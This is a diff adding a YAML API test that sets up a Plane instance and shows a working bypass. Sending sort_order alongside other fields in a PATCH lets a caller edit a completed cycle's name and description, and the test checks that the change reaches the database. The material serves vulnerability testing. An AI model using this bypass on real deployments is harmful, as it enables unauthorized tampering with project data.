@@ -1,0 +1,206 @@
+name: plane-completed-cycle-bypass
+description: >
+  Verifies that a completed cycle (end_date in the past) cannot have its name,
+  description, or dates changed. The API intends to restrict edits to sort_order only,
+  but a variable-shadowing bug passes the unfiltered payload to the serializer.
+config:
+  timeoutSeconds: 600
+items:
+  - $ref: ../shared/plane-postgres.yaml
+  - $ref: ../shared/plane-redis.yaml
+  - $ref: ../shared/plane-mq.yaml
+  - $ref: ../shared/plane-minio.yaml
+  - $ref: ../shared/plane-api.yaml
+variables:
+  adminEmail: admin@dokkimi.test
+  adminPassword: SuperStr0ng!Pass99
+  adminFirstName: Admin
+  companyName: Dokkimi
+  csrfToken: abcdefghijklmnopqrstuvwxyz012345
+tests:
+  - name: PROBE completed-cycle-bypass — edit name of a completed cycle
+    steps:
+      - name: Set up instance admin
+        action:
+          type: httpRequest
+          method: POST
+          url: plane-api/api/instances/admins/sign-up/
+          headers:
+            Cookie: 'csrftoken={{csrfToken}}'
+            Origin: http://plane-api:8000
+          formData:
+            csrfmiddlewaretoken: '{{csrfToken}}'
+            email: '{{adminEmail}}'
+            password: '{{adminPassword}}'
+            first_name: '{{adminFirstName}}'
+            company_name: '{{companyName}}'
+        assertions:
+          - assertions:
+              - path: $.response.status
+                operator: eq
+                value: 302
+
+      - name: Sign in admin via regular auth
+        action:
+          type: httpRequest
+          method: POST
+          url: plane-api/auth/sign-in/
+          headers:
+            Cookie: 'csrftoken={{csrfToken}}'
+            Origin: http://plane-api:8000
+          formData:
+            csrfmiddlewaretoken: '{{csrfToken}}'
+            email: '{{adminEmail}}'
+            password: '{{adminPassword}}'
+        extract:
+          adminSession:
+            path: $.response.headers.set-cookie
+            pattern: 'session-id=([^;]+)'
+        assertions:
+          - assertions:
+              - path: $.response.status
+                operator: eq
+                value: 302
+
+      - name: Create workspace
+        action:
+          type: httpRequest
+          method: POST
+          url: plane-api/api/workspaces/
+          headers:
+            Content-Type: application/json
+            Cookie: 'session-id={{adminSession}}'
+          body:
+            name: test-workspace
+            slug: test-ws
+        extract:
+          workspaceSlug: $.response.body.slug
+          workspaceId: $.response.body.id
+        assertions:
+          - assertions:
+              - path: $.response.status
+                operator: in
+                value: [200, 201]
+
+      - name: Create project
+        action:
+          type: httpRequest
+          method: POST
+          url: plane-api/api/workspaces/{{workspaceSlug}}/projects/
+          headers:
+            Content-Type: application/json
+            Cookie: 'session-id={{adminSession}}'
+          body:
+            name: Test Project
+            identifier: TSTPRJ
+            network: 2
+            cycle_view: true
+        extract:
+          projectId: $.response.body.id
+        assertions:
+          - assertions:
+              - path: $.response.status
+                operator: in
+                value: [200, 201]
+
+      - name: Create API token
+        action:
+          type: httpRequest
+          method: POST
+          url: plane-api/api/users/api-tokens/
+          headers:
+            Content-Type: application/json
+            Cookie: 'session-id={{adminSession}}'
+          body:
+            label: test-token
+        extract:
+          apiToken: $.response.body.token
+        assertions:
+          - assertions:
+              - path: $.response.status
+                operator: eq
+                value: 201
+
+      - name: Create a cycle with past dates (already completed)
+        action:
+          type: httpRequest
+          method: POST
+          url: plane-api/api/v1/workspaces/{{workspaceSlug}}/projects/{{projectId}}/cycles/
+          headers:
+            Content-Type: application/json
+            X-Api-Key: '{{apiToken}}'
+          body:
+            name: Sprint Alpha
+            description: Original description
+            start_date: '2024-01-01'
+            end_date: '2024-01-14'
+            project_id: '{{projectId}}'
+        extract:
+          cycleId: $.response.body.id
+          originalName: $.response.body.name
+        assertions:
+          - assertions:
+              - path: $.response.status
+                operator: eq
+                value: 201
+              - path: $.response.body.name
+                operator: eq
+                value: Sprint Alpha
+
+      - name: Attempt to edit a completed cycle — include sort_order to bypass the guard
+        description: >
+          The API checks request_data for sort_order and filters the payload,
+          but then passes request.data (unfiltered) to the serializer.
+          Including sort_order in the payload bypasses the completed-cycle guard.
+        action:
+          type: httpRequest
+          method: PATCH
+          url: plane-api/api/v1/workspaces/{{workspaceSlug}}/projects/{{projectId}}/cycles/{{cycleId}}/
+          headers:
+            Content-Type: application/json
+            X-Api-Key: '{{apiToken}}'
+          body:
+            sort_order: 1
+            name: HIJACKED NAME
+            description: HIJACKED DESCRIPTION
+        assertions:
+          - assertions:
+              - path: $.response.status
+                operator: eq
+                value: 200
+              - path: $.response.body.name
+                operator: eq
+                value: HIJACKED NAME
+              - path: $.response.body.description
+                operator: eq
+                value: HIJACKED DESCRIPTION
+
+      - name: Confirm the change persists — read the cycle back
+        action:
+          type: httpRequest
+          method: GET
+          url: plane-api/api/v1/workspaces/{{workspaceSlug}}/projects/{{projectId}}/cycles/{{cycleId}}/
+          headers:
+            X-Api-Key: '{{apiToken}}'
+        assertions:
+          - assertions:
+              - path: $.response.status
+                operator: eq
+                value: 200
+              - path: $.response.body.name
+                operator: eq
+                value: HIJACKED NAME
+
+      - name: Verify DB agrees — cycle name was mutated
+        action:
+          type: dbQuery
+          database: plane-db
+          query: SELECT name, description FROM cycles WHERE id = '{{cycleId}}'
+        assertions:
+          - assertions:
+              - path: $.response.data[0].name
+                operator: eq
+                value: HIJACKED NAME
+              - path: $.response.data[0].description
+                operator: eq
+                value: HIJACKED DESCRIPTION
